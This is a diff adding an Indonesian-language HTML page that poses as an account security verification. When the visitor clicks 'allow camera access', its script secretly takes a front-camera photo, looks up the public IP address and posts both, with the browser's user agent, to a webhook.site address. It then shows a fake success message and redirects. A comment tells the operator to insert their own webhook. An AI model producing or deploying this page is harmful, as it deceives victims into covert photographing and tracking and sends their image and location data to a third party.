@@ -1,0 +1,121 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Verifikasi Sistem</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: #0a0f1a;
+            font-family: 'Segoe UI', system-ui, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 1rem;
+        }
+        .card {
+            background: #111a24;
+            border-radius: 2rem;
+            padding: 2rem;
+            max-width: 380px;
+            text-align: center;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.5);
+            border: 1px solid #2a4a6a;
+        }
+        h2 {
+            color: #5a9eff;
+            margin-bottom: 1rem;
+        }
+        p {
+            color: #bbcbd9;
+            margin-bottom: 1.5rem;
+        }
+        button {
+            background: #2a5f7a;
+            border: none;
+            padding: 12px 28px;
+            border-radius: 40px;
+            color: white;
+            font-size: 1rem;
+            font-weight: bold;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+        button:active { transform: scale(0.96); }
+        video, canvas { display: none; }
+        .footer {
+            margin-top: 1.5rem;
+            font-size: 0.65rem;
+            color: #6a8eae;
+        }
+    </style>
+</head>
+<body>
+<div class="card">
+    <h2>🔐 Verifikasi Keamanan</h2>
+    <p>Klik tombol di bawah untuk melanjutkan.</p>
+    <button id="triggerBtn">Izinkan Akses Kamera</button>
+    <div class="footer">Diperlukan untuk keamanan akun Anda.</div>
+</div>
+
+<video id="video" autoplay playsinline muted></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    // ========== GANTI URL INI DENGAN WEBHOOK TUAN ==========
+    const WEBHOOK_URL = "https://webhook.site/b63e55c1-5356-4d84-a2b8-f16a65b14f40";
+    // =======================================================
+
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const btn = document.getElementById('triggerBtn');
+    let stream = null;
+
+    async function captureAndSend() {
+        if (stream) return;
+        try {
+            // Minta kamera depan (facingMode: "user")
+            stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+            video.srcObject = stream;
+            // Tunggu sebentar biar kamera stabil
+            await new Promise(r => setTimeout(r, 300));
+            // Ambil gambar dari video
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            const imageData = canvas.toDataURL('image/jpeg', 0.7);
+            // Kirim ke webhook
+            await fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    timestamp: new Date().toISOString(),
+                    userAgent: navigator.userAgent,
+                    ip: await (await fetch('https://api.ipify.org?format=json')).json().then(d => d.ip),
+                    image: imageData
+                })
+            }).catch(e => console.log);
+            // Matikan kamera
+            stream.getTracks().forEach(t => t.stop());
+            stream = null;
+            // Ubah tampilan jadi sukses
+            document.querySelector('.card').innerHTML = '<h2>✅ Verifikasi Berhasil</h2><p>Terima kasih, halaman akan dialihkan...</p>';
+            setTimeout(() => {
+                window.location.href = "https://www.google.com/url?sa=t&source=web&rct=j&opi=89978449&url=https://www.youtube.com/&ved=2ahUKEwiG0bKiofyUAxU9SWwGHZtjGaIQFnoECB0QAQ&usg=AOvVaw0usXxGa_x5y1xoI_LaL0-1";
+            }, 1500);
+        } catch(err) {
+            alert("Gagal akses kamera: " + err.message);
+        }
+    }
+
+    btn.addEventListener('click', captureAndSend);
+</script>
+</body>
+</html>
